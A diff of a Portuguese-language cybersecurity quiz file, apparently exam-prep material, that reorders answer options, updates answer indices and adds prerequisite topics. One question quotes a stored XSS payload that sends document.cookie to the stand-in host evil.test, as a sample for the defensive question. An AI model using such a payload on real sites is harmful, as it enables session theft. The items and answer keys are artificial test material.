@@ -77,47 +77,47 @@ quiz:
   question: Um analista de banco clicou em um link de e-mail corporativo falso (spear phishing) idêntico ao portal interno e informou usuário, senha e código TOTP de 6 dígitos em um proxy reverso controlado pelo atacante (Adversary-in-the-Middle), que capturou o cookie de sessão autenticado. Qual mecanismo de autenticação mitiga estruturalmente esse tipo de phishing por estar vinculado criptograficamente ao domínio legítimo?
   options:
   - Aumento do tamanho da senha para 10 caracteres
-  - Chave de segurança FIDO2 / WebAuthn (Passkeys)
-  - Envio do código OTP por SMS
   - Habilitação de ICMP Echo no firewall
+  - Envio do código OTP por SMS
+  - Chave de segurança FIDO2 / WebAuthn (Passkeys)
   - Troca do switch Layer 2 por Hub
-  correctIndex: 1
+  correctIndex: 3
   explanation: FIDO2/WebAuthn assina o desafio incluindo a origem (RP ID / domínio) validada pelo navegador, impedindo que um domínio de phishing reutilize a resposta criptográfica.
 - id: atk-fgv-3
   bank: FGV
   format: multiple-choice
   question: 'Em uma aplicação web bancária em Java, um campo de comentário é salvo no banco de dados e posteriormente exibido na tela de atendimento de outros operadores sem escape HTML. Um atacante inseriu `<script>fetch(''https://evil.test/?c=''+document.cookie)</script>`, sequestrando sessões de operadores. Esse ataque e duas defesas eficazes são:'
   options:
-  - SQL Injection; Prepared Statements e índice B-Tree
   - XSS Armazenado (Stored XSS); escape contextual na saída e cookie de sessão com flag HttpOnly + CSP
+  - SQL Injection; Prepared Statements e índice B-Tree
   - Buffer Overflow; ASLR e Stack Canaries
   - ARP Spoofing; Dynamic ARP Inspection e DHCP Snooping
   - UDP Flood; Anycast e scrubbing center
-  correctIndex: 1
+  correctIndex: 0
   explanation: Trata-se de XSS Armazenado (execução no navegador dos operadores). Escape contextual impede a interpretação como script, HttpOnly impede leitura de cookie via JS e CSP restringe origens de script.
 - id: atk-fgv-4
   bank: FGV
   format: multiple-choice
   question: Um serviço crítico em C++ recebeu entrada de rede sem verificação de comprimento e sofreu sobrescrita do endereço de retorno na pilha (stack), permitindo redirecionar o fluxo de execução. Além da correção do código com verificação de limites, quais proteções de compilação/SO dificultam a exploração desse tipo de falha?
   options:
-  - ASLR (Address Space Layout Randomization), DEP/NX (pilha não executável) e Stack Canaries
+  - DNSSEC e BGP RPKI
   - SPF, DKIM e DMARC
   - NAT, PAT e DHCP Snooping
   - Prepared Statements e CORS
-  - DNSSEC e BGP RPKI
-  correctIndex: 0
+  - ASLR (Address Space Layout Randomization), DEP/NX (pilha não executável) e Stack Canaries
+  correctIndex: 4
   explanation: ASLR randomiza endereços de memória, DEP/NX marca a stack como não executável e Stack Canaries detectam corrupção da pilha antes do retorno da função.
 - id: atk-fgv-5
   bank: FGV
   format: multiple-choice
   question: Um portal governamental sofreu ataque DDoS volumétrico por amplificação DNS/NTP utilizando IP Spoofing, saturando completamente o link de entrada da instituição antes mesmo de os pacotes alcançarem o firewall local. Por que o rate limiting configurado apenas no firewall interno não resolveu o incidente?
   options:
-  - Porque o rate limiting local só atua após o tráfego já ter congestionado o enlace de acesso; a mitigação exige centro de limpeza (scrubbing) upstream / Anycast e filtragem de origem (BCP 38) na rede
-  - Porque DNS utiliza apenas TCP porta 80
   - Porque firewalls não processam pacotes IPv4
+  - Porque DNS utiliza apenas TCP porta 80
+  - Porque o rate limiting local só atua após o tráfego já ter congestionado o enlace de acesso; a mitigação exige centro de limpeza (scrubbing) upstream / Anycast e filtragem de origem (BCP 38) na rede
   - Porque IP Spoofing só ocorre na camada de enlace Ethernet
   - Porque UDP não possui cabeçalho IP
-  correctIndex: 0
+  correctIndex: 2
   explanation: Quando o volume excede a capacidade do link de entrada, descartar pacotes localmente no firewall não libera o enlace já saturado; é necessário scrubbing/Anycast upstream.
 - id: atk-ceb-1
   bank: CEBRASPE
@@ -194,12 +194,12 @@ quiz:
 - id: atk-ceb-9
   bank: CEBRASPE
   format: cebraspe-ce
-  question: (Inédita — Cebraspe) Linguagens memory-safe como Rust e Java reduzem drasticamente a ocorrência de Buffer Overflow em comparação com C/C++ por realizarem verificação automática de limites e gestão segura de memória.
+  question: '[CEBRASPE] Linguagens memory-safe como Rust e Java aumentam a incidência de Buffer Overflow em comparação com C/C++ por exigirem manipulação manual direta de ponteiros sem verificação de limites.'
   options:
   - Certo
   - Errado
-  correctIndex: 0
-  explanation: Certo. A verificação automática de limites (bounds checking) elimina a classe tradicional de estouro de buffer presente em ponteiros crus de C/C++.
+  correctIndex: 1
+  explanation: ERRADO. Linguagens memory-safe realizam verificação automática de limites (bounds checking) e gerenciamento seguro de memória, reduzindo drasticamente Buffer Overflows.
 - id: atk-ceb-10
   bank: CEBRASPE
   format: cebraspe-ce
@@ -330,4 +330,14 @@ discursivas:
     expected: Mecanismo de Phishing AiTM e mitigação na camada de identidade (FIDO2/WebAuthn vinculado ao domínio legítimo)
   modelAnswer: 'Os três vetores explorados atingem camadas distintas e exigem controles estruturais específicos. Na camada de enlace (L2), o ARP Spoofing explora a ausência de autenticação nativa do protocolo ARP: o atacante envia respostas ARP falsas na LAN associando seu endereço MAC ao IP do gateway, redirecionando o tráfego das vítimas para si (Man-in-the-Middle). A mitigação estrutural consiste em habilitar DHCP Snooping combinado com Dynamic ARP Inspection (DAI) nos switches gerenciáveis — que valida pacotes ARP contra a tabela de bindings confiável —, além de impor criptografia ponta a ponta (TLS) e Port Security contra MAC Flooding. Na camada de aplicação (L7), o SQL Injection ocorre quando dados fornecidos pelo usuário são concatenados diretamente em comandos SQL, permitindo alterar a lógica da consulta. Embora um WAF forneça proteção compensatória temporária, a correção definitiva exige o uso estrito de consultas parametrizadas (Prepared Statements), separando código de dado, aliado
     ao princípio do menor privilégio na conta de banco. Por fim, no phishing Adversary-in-the-Middle (AiTM), um proxy reverso malicioso captura credenciais, códigos TOTP e cookies de sessão válidos em tempo real. Como o TOTP não valida o domínio acessado, a contramedida estrutural é adotar autenticação resistente a phishing baseada em FIDO2/WebAuthn (Passkeys), cujo protocolo vincula criptograficamente a resposta de autenticação à origem legítima validada pelo navegador.'
+prerequisites:
+- term: ARP, DNS, VLAN, DHCP & BGP
+  summary: Protocolos fundamentais de rede local, roteamento e atribuição dinâmica de endereços.
+  lessonSlug: core-ip-transport-routing
+- term: SQL, SGBD, HTML, JS & TLS
+  summary: Linguagem de consulta relacional, execução client-side em navegador e canal cifrado.
+  lessonSlug: web-apis-languages-translators
+- term: FIDO2, MFA, TOTP & SMS
+  summary: Autenticação multifator e diferença entre tokens OTP e chaves vinculadas à origem.
+  lessonSlug: zero-trust-iam-ad-hardening
 ---
